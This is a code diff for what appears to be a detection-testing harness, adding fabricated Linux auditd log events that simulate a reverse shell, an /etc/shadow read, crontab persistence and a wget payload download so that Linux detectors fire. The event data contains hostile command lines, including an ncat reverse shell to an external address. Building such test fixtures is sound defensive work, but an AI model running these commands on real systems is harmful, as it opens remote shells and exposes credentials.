@@ -119,3 +119,59 @@ def all_scripts() -> List[str]:
         "lolbin_certutil.py", "defender_disable.py", "obfuscated_cmd.py",
         "lsass_access.py",
     ]
+
+
+# ===========================================================================
+# LINUX (auditd) poisoned logs
+# ===========================================================================
+# The Windows events above are Sysmon-shaped. The Linux client (auditd) sends a
+# completely different schema (schemas.logs.AuditLog), so attacks against the
+# Linux node must be auditd-shaped to be realistic AND to trip the Linux
+# detectors in detection/rules/linux_auditd.py.
+
+LINUX_VIRUSES = [
+    "linux_reverse_shell.sh",
+    "linux_cred_dump.sh",
+    "linux_cron_persist.sh",
+    "linux_wget_payload.sh",
+]
+
+
+def build_auditd_events(virus_script: str, user: str = "1000") -> List[Dict[str, Any]]:
+    """Return poisoned auditd event(s) that trip the matching Linux detector."""
+    table: Dict[str, List[Dict[str, Any]]] = {
+        # T1059.004 -> "Linux Reverse Shell"  (ncat reverse shell)
+        "linux_reverse_shell.sh": [{
+            "event_type": "auditd", "record_id": "poison",
+            "event_types": ["SYSCALL", "EXECVE", "CONNECT", "PROCTITLE"],
+            "exe": "/usr/bin/ncat", "exe_name": "ncat", "cwd": "/home/client",
+            "user_name": user, "isUserSudo": True,
+            "out_access_addr": _EXT_IP, "addr": _EXT_IP, "port": "4444",
+            "proctitle": "ncat " + _EXT_IP + " 4444 -e /bin/bash",
+        }],
+        # T1003.008 -> "Linux Credential Access"  (read /etc/shadow)
+        "linux_cred_dump.sh": [{
+            "event_type": "auditd", "record_id": "poison",
+            "event_types": ["SYSCALL", "EXECVE", "PATH", "PROCTITLE"],
+            "exe": "/usr/bin/cat", "exe_name": "cat", "cwd": "/root",
+            "user_name": user, "isUserSudo": True,
+            "name": "/etc/shadow", "proctitle": "cat /etc/shadow",
+        }],
+        # T1053.003 -> "Linux Persistence"  (crontab edit)
+        "linux_cron_persist.sh": [{
+            "event_type": "auditd", "record_id": "poison",
+            "event_types": ["SYSCALL", "EXECVE", "PROCTITLE"],
+            "exe": "/usr/bin/crontab", "exe_name": "crontab", "cwd": "/home/client",
+            "user_name": user, "isUserSudo": True,
+            "proctitle": "crontab -",
+        }],
+        # T1105 -> "Linux Tool Transfer"  (wget remote payload)
+        "linux_wget_payload.sh": [{
+            "event_type": "auditd", "record_id": "poison",
+            "event_types": ["SYSCALL", "EXECVE", "CONNECT", "PROCTITLE"],
+            "exe": "/usr/bin/wget", "exe_name": "wget", "cwd": "/tmp",
+            "user_name": user, "isUserSudo": True, "out_access_addr": _EXT_IP,
+            "proctitle": "wget http://" + _EXT_IP + "/payload.sh -O /tmp/p.sh",
+        }],
+    }
+    return table.get(virus_script, [])
